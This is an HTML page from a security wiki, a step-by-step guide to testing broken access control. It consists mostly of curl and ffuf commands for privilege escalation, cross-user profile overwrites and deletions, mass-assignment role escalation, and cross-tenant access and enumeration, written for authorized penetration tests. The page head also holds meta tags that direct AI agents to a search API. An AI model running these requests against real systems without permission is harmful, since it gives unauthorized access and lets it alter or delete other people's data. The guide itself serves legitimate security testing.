@@ -1,0 +1,402 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing for Broken Access Control | risks.dev</title>
+<meta name="description" content="Systematically tests web applications and APIs for broken access control (OWASP A01:2021), including privilege escalation, missing function-level...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-for-broken-access-control">
+<meta property="og:title" content="Testing for Broken Access Control | risks.dev">
+<meta property="og:description" content="Systematically tests web applications and APIs for broken access control (OWASP A01:2021), including privilege escalation, missing function-level...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-for-broken-access-control">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing for Broken Access Control</h1>
+<p class="lead">Systematically tests web applications and APIs for broken access control (OWASP A01:2021), including privilege escalation, missing function-level checks, insecure direct object references, and multi-tenant data leakage, using Burp Suite with the Authorize extension. Use during authorized penetration tests or RBAC/multi-tenant authorization audits.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests as the primary assessment for OWASP A01:2021 - Broken Access Control</li>
+<li>When evaluating role-based access control (RBAC) implementations across all application endpoints</li>
+<li>For testing multi-tenant applications where users in one organization should not access another&#39;s data</li>
+<li>When assessing API endpoints for missing or inconsistent authorization checks</li>
+<li>During security audits where privilege escalation and unauthorized access are primary concerns</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>Burp Suite Professional</strong>: With Authorize extension for automated access control testing</li>
+<li><strong>Multiple test accounts</strong>: Accounts at each role level (admin, manager, user, guest)</li>
+<li><strong>Application role matrix</strong>: Documentation of what each role should and should not access</li>
+<li><strong>curl/httpie</strong>: For manual endpoint testing with different authentication contexts</li>
+<li><strong>ffuf</strong>: For discovering hidden endpoints that may lack access controls</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-map-all-endpoints-and-create-access-control-matrix">Step 1: Map All Endpoints and Create Access Control Matrix</h3>
+<p>Document every endpoint and the expected access level for each role.</p>
+<pre tabindex="0"><code># Extract all endpoints from Burp Site Map
+# Target &gt; Site Map &gt; Right-click &gt; Copy URLs in this host
+
+# Build a matrix of endpoints vs roles:
+# | Endpoint              | Admin | Manager | User | Guest |
+# |-----------------------|-------|---------|------|-------|
+# | GET /admin/dashboard  | Allow | Deny    | Deny | Deny  |
+# | GET /api/users        | Allow | Allow   | Deny | Deny  |
+# | PUT /api/users/{id}   | Allow | Deny    | Own  | Deny  |
+# | DELETE /api/posts/{id} | Allow | Allow   | Own  | Deny  |
+
+# Discover hidden endpoints
+ffuf -u &quot;https://target.example.com/FUZZ&quot; \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt \
+  -mc 200,301,302,403 -fc 404 \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot; \
+  -o endpoints.json -of json
+
+# API endpoint discovery
+ffuf -u &quot;https://target.example.com/api/v1/FUZZ&quot; \
+  -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt \
+  -mc 200,201,204,301,302,401,403,405 -fc 404 \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot;</code></pre>
+<h3 id="s-step-2-configure-automated-access-control-testing">Step 2: Configure Automated Access Control Testing</h3>
+<p>Set up Burp Authorize extension for parallel role-based testing.</p>
+<pre tabindex="0"><code># Install Authorize extension:
+# Burp &gt; Extender &gt; BApp Store &gt; Search &quot;Authorize&quot; &gt; Install
+
+# Configuration for three-tier testing:
+# 1. Browse the application as Admin (capture all requests)
+# 2. In Authorize tab:
+#    a. Add Regular User's session token in &quot;Replace cookies/headers&quot;
+#    b. Optionally add a second row for Unauthenticated (no auth header)
+
+# Example header replacement setup:
+# Row 1 (Low-privilege user):
+#   Cookie: session=low_priv_user_session
+#   Authorization: Bearer low_priv_token
+#
+# Row 2 (Unauthenticated):
+#   [Empty - removes all auth headers]
+
+# Enable interception in Authorize:
+# - Check &quot;Intercept requests from Proxy&quot;
+# - Check &quot;Intercept requests from Repeater&quot;
+
+# Authorize shows results as:
+# Green  = Properly restricted (different response for different user)
+# Red    = POTENTIALLY VULNERABLE (same response regardless of role)
+# Orange = Uncertain (needs manual verification)</code></pre>
+<h3 id="s-step-3-test-vertical-privilege-escalation">Step 3: Test Vertical Privilege Escalation</h3>
+<p>Attempt to access higher-privilege functionality with lower-privilege accounts.</p>
+<pre tabindex="0"><code># Collect tokens for each role
+ADMIN_TOKEN=&quot;Bearer admin_jwt_here&quot;
+MANAGER_TOKEN=&quot;Bearer manager_jwt_here&quot;
+USER_TOKEN=&quot;Bearer user_jwt_here&quot;
+
+# Test admin endpoints with user token
+ADMIN_ENDPOINTS=(
+  &quot;GET /admin/dashboard&quot;
+  &quot;GET /admin/users&quot;
+  &quot;POST /admin/users/create&quot;
+  &quot;PUT /admin/settings&quot;
+  &quot;DELETE /admin/users/5&quot;
+  &quot;GET /admin/logs&quot;
+  &quot;GET /admin/reports/export&quot;
+  &quot;POST /admin/backup&quot;
+)
+
+for entry in &quot;${ADMIN_ENDPOINTS[@]}&quot;; do
+  method=$(echo &quot;$entry&quot; | cut -d' ' -f1)
+  endpoint=$(echo &quot;$entry&quot; | cut -d' ' -f2)
+  echo -n &quot;$method $endpoint (as user): &quot;
+  status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -X &quot;$method&quot; \
+    -H &quot;Authorization: $USER_TOKEN&quot; \
+    -H &quot;Content-Type: application/json&quot; \
+    &quot;https://target.example.com$endpoint&quot;)
+  if [ &quot;$status&quot; == &quot;200&quot; ] || [ &quot;$status&quot; == &quot;201&quot; ]; then
+    echo &quot;VULNERABLE ($status)&quot;
+  else
+    echo &quot;OK ($status)&quot;
+  fi
+done
+
+# Test with method override headers
+curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+  -X POST \
+  -H &quot;Authorization: $USER_TOKEN&quot; \
+  -H &quot;X-HTTP-Method-Override: DELETE&quot; \
+  &quot;https://target.example.com/admin/users/5&quot;
+
+# Test with different HTTP methods
+for method in GET POST PUT PATCH DELETE OPTIONS HEAD; do
+  echo -n &quot;$method /admin/users: &quot;
+  curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -X &quot;$method&quot; \
+    -H &quot;Authorization: $USER_TOKEN&quot; \
+    &quot;https://target.example.com/admin/users&quot;
+  echo
+done</code></pre>
+<h3 id="s-step-4-test-horizontal-privilege-escalation">Step 4: Test Horizontal Privilege Escalation</h3>
+<p>Verify that users cannot access resources belonging to other users at the same privilege level.</p>
+<pre tabindex="0"><code># User A (ID: 101) testing access to User B's (ID: 102) resources
+USER_A_TOKEN=&quot;Bearer user_a_jwt&quot;
+
+RESOURCES=(
+  &quot;/api/users/102/profile&quot;
+  &quot;/api/users/102/orders&quot;
+  &quot;/api/users/102/messages&quot;
+  &quot;/api/users/102/documents&quot;
+  &quot;/api/users/102/settings&quot;
+  &quot;/api/users/102/payment-methods&quot;
+)
+
+for resource in &quot;${RESOURCES[@]}&quot;; do
+  echo -n &quot;GET $resource: &quot;
+  response=$(curl -s -w &quot;\n%{http_code}&quot; \
+    -H &quot;Authorization: $USER_A_TOKEN&quot; \
+    &quot;https://target.example.com$resource&quot;)
+  status=$(echo &quot;$response&quot; | tail -1)
+  body_len=$(echo &quot;$response&quot; | head -n -1 | wc -c)
+  if [ &quot;$status&quot; == &quot;200&quot; ] &amp;&amp; [ &quot;$body_len&quot; -gt 50 ]; then
+    echo &quot;VULNERABLE ($status, $body_len bytes)&quot;
+  else
+    echo &quot;OK ($status)&quot;
+  fi
+done
+
+# Test write operations across users
+curl -s -X PUT \
+  -H &quot;Authorization: $USER_A_TOKEN&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;name&quot;:&quot;Hacked&quot;,&quot;email&quot;:&quot;hacked@evil.com&quot;}' \
+  &quot;https://target.example.com/api/users/102/profile&quot; -w &quot;%{http_code}&quot;
+
+# Test delete operations
+curl -s -X DELETE \
+  -H &quot;Authorization: $USER_A_TOKEN&quot; \
+  &quot;https://target.example.com/api/users/102/documents/1&quot; -w &quot;%{http_code}&quot;</code></pre>
+<h3 id="s-step-5-test-function-level-access-control">Step 5: Test Function-Level Access Control</h3>
+<p>Verify that specific functions enforce authorization properly.</p>
+<pre tabindex="0"><code># Test unauthenticated access to protected endpoints
+PROTECTED_ENDPOINTS=(
+  &quot;/api/user/profile&quot;
+  &quot;/api/transactions&quot;
+  &quot;/api/settings&quot;
+  &quot;/admin/dashboard&quot;
+  &quot;/api/export/users&quot;
+)
+
+for endpoint in &quot;${PROTECTED_ENDPOINTS[@]}&quot;; do
+  echo -n &quot;No auth: GET $endpoint: &quot;
+  curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    &quot;https://target.example.com$endpoint&quot;
+  echo
+done
+
+# Test with expired/invalid tokens
+curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+  -H &quot;Authorization: Bearer invalid_token_here&quot; \
+  &quot;https://target.example.com/api/user/profile&quot;
+
+# Test role manipulation in JWT claims
+# If JWT contains role claim, try modifying it
+# (requires JWT vulnerability - see JWT testing skill)
+
+# Test parameter-based role escalation
+curl -s -X PUT \
+  -H &quot;Authorization: $USER_TOKEN&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;role&quot;:&quot;admin&quot;,&quot;is_admin&quot;:true,&quot;permissions&quot;:[&quot;admin&quot;,&quot;superuser&quot;]}' \
+  &quot;https://target.example.com/api/users/101/profile&quot;
+
+# Test registration with elevated role
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;email&quot;:&quot;new@test.com&quot;,&quot;password&quot;:&quot;Test123!&quot;,&quot;role&quot;:&quot;admin&quot;}' \
+  &quot;https://target.example.com/api/auth/register&quot;</code></pre>
+<h3 id="s-step-6-test-multi-tenant-isolation">Step 6: Test Multi-Tenant Isolation</h3>
+<p>Verify that tenant boundaries are enforced in multi-tenant applications.</p>
+<pre tabindex="0"><code># User in Tenant A testing access to Tenant B's resources
+TENANT_A_TOKEN=&quot;Bearer tenant_a_user_jwt&quot;
+
+# Direct tenant resource access
+curl -s -H &quot;Authorization: $TENANT_A_TOKEN&quot; \
+  &quot;https://target.example.com/api/organizations/tenant-b-id/users&quot; | jq .
+
+curl -s -H &quot;Authorization: $TENANT_A_TOKEN&quot; \
+  &quot;https://target.example.com/api/organizations/tenant-b-id/settings&quot; | jq .
+
+# Test tenant switching via header
+curl -s -H &quot;Authorization: $TENANT_A_TOKEN&quot; \
+  -H &quot;X-Tenant-ID: tenant-b-id&quot; \
+  &quot;https://target.example.com/api/users&quot; | jq .
+
+# Test tenant ID in request body
+curl -s -X POST \
+  -H &quot;Authorization: $TENANT_A_TOKEN&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;tenant_id&quot;:&quot;tenant-b-id&quot;,&quot;query&quot;:&quot;SELECT * FROM users&quot;}' \
+  &quot;https://target.example.com/api/reports/custom&quot;
+
+# Enumerate tenant IDs
+ffuf -u &quot;https://target.example.com/api/organizations/FUZZ&quot; \
+  -w &lt;(seq 1 100) \
+  -H &quot;Authorization: $TENANT_A_TOKEN&quot; \
+  -mc 200 -t 10 -rate 20</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Vertical Privilege Escalation</strong></td>
+<td>Lower-privilege user accessing higher-privilege functionality (user -&gt; admin)</td>
+</tr>
+<tr>
+<td><strong>Horizontal Privilege Escalation</strong></td>
+<td>User accessing another user&#39;s resources at the same privilege level</td>
+</tr>
+<tr>
+<td><strong>Function-Level Access Control</strong></td>
+<td>Authorization checks on specific features/functions regardless of URL</td>
+</tr>
+<tr>
+<td><strong>RBAC</strong></td>
+<td>Role-Based Access Control - permissions assigned to roles, roles assigned to users</td>
+</tr>
+<tr>
+<td><strong>ABAC</strong></td>
+<td>Attribute-Based Access Control - permissions based on user/resource/environment attributes</td>
+</tr>
+<tr>
+<td><strong>Multi-Tenant Isolation</strong></td>
+<td>Ensuring data and functionality separation between different organizations/tenants</td>
+</tr>
+<tr>
+<td><strong>Insecure Direct Object Reference</strong></td>
+<td>Accessing objects by manipulating identifiers without authorization checks</td>
+</tr>
+<tr>
+<td><strong>Missing Function-Level Check</strong></td>
+<td>Endpoint exists but does not verify the caller has permission to invoke it</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>Request interception and role-based testing</td>
+</tr>
+<tr>
+<td><strong>Authorize (Burp Extension)</strong></td>
+<td>Automated access control testing across sessions</td>
+</tr>
+<tr>
+<td><strong>AutoRepeater (Burp Extension)</strong></td>
+<td>Automatically replays requests with different auth contexts</td>
+</tr>
+<tr>
+<td><strong>Postman</strong></td>
+<td>API testing with environment switching between roles</td>
+</tr>
+<tr>
+<td><strong>ffuf</strong></td>
+<td>Discovering hidden endpoints that may lack access controls</td>
+</tr>
+<tr>
+<td><strong>OWASP ZAP</strong></td>
+<td>Access control testing with context-aware scanning</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-admin-panel-without-auth-check">Scenario 1: Admin Panel Without Auth Check</h3>
+<p>The <code>/admin/dashboard</code> endpoint returns the admin panel when accessed with a regular user&#39;s session token. The front-end hides the admin menu, but the back-end does not enforce role checks.</p>
+<h3 id="s-scenario-2-api-endpoint-missing-authorization">Scenario 2: API Endpoint Missing Authorization</h3>
+<p>The <code>DELETE /api/users/{id}</code> endpoint checks for authentication (valid token) but not authorization (admin role). Any authenticated user can delete any other user&#39;s account.</p>
+<h3 id="s-scenario-3-tenant-data-leakage">Scenario 3: Tenant Data Leakage</h3>
+<p>A SaaS application uses <code>tenant_id</code> in API request headers. Changing the <code>X-Tenant-ID</code> header to another tenant&#39;s ID returns their data, bypassing tenant isolation.</p>
+<h3 id="s-scenario-4-mass-assignment-role-escalation">Scenario 4: Mass Assignment Role Escalation</h3>
+<p>The user profile update endpoint at <code>PUT /api/users/{id}</code> accepts a <code>role</code> field in the JSON body. Submitting <code>&quot;role&quot;:&quot;admin&quot;</code> alongside a profile update elevates the user to administrator.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Broken Access Control Assessment Report
+
+**Target**: target.example.com
+**Assessment Date**: 2024-01-15
+**OWASP Category**: A01:2021 - Broken Access Control
+
+### Access Control Matrix Results
+| Endpoint | Admin | Manager | User | Guest | Expected | Actual |
+|----------|-------|---------|------|-------|----------|--------|
+| GET /admin/dashboard | 200 | 200 | 200 | 302 | Admin only | FAIL |
+| DELETE /api/users/{id} | 200 | 200 | 200 | 401 | Admin only | FAIL |
+| GET /api/users/other/profile | 200 | 200 | 200 | 401 | Own only | FAIL |
+| PUT /api/users/other/settings | 200 | 200 | 200 | 401 | Own only | FAIL |
+| GET /api/org/other-tenant | 200 | 200 | 200 | 401 | Same tenant | FAIL |
+
+### Critical Findings
+1. **Vertical Escalation**: Regular users can access /admin/* endpoints
+2. **Horizontal IDOR**: Users can read/modify other users' profiles
+3. **Tenant Isolation**: Cross-tenant data access via header manipulation
+4. **Mass Assignment**: Role escalation via profile update endpoint
+
+### Impact
+- Complete administrative access for any authenticated user
+- Full user data access across all accounts (15,000+ users)
+- Cross-tenant data breach affecting 200+ organizations
+- Account takeover via profile modification
+
+### Recommendation
+1. Implement server-side authorization checks on every endpoint
+2. Use a centralized authorization middleware/framework
+3. Enforce object-level authorization (verify ownership before access)
+4. Validate tenant context server-side, never from client headers
+5. Use allowlists for mass assignment (only permit expected fields)
+6. Implement audit logging for all access control decisions</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-for-broken-access-control</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1068</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-authorize-burp-extension">Authorize (Burp Extension)</a>, <a href="/wiki/security-tools#t-autorepeater-burp-extension">AutoRepeater (Burp Extension)</a>, <a href="/wiki/security-tools#t-postman">Postman</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a></li>
+<li><a href="/skills/testing-for-broken-access-control/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-broken-function-level-authorization">Exploiting Broken Function Level Authorization</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-oauth-misconfiguration">Exploiting OAuth Misconfiguration</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/configuring-oauth2-authorization-flow">Configuring OAuth 2.0 Authorization Flow</a></li><li><a href="/wiki/guides/testing-api-for-broken-object-level-authorization">Testing API for Broken Object Level Authorization</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
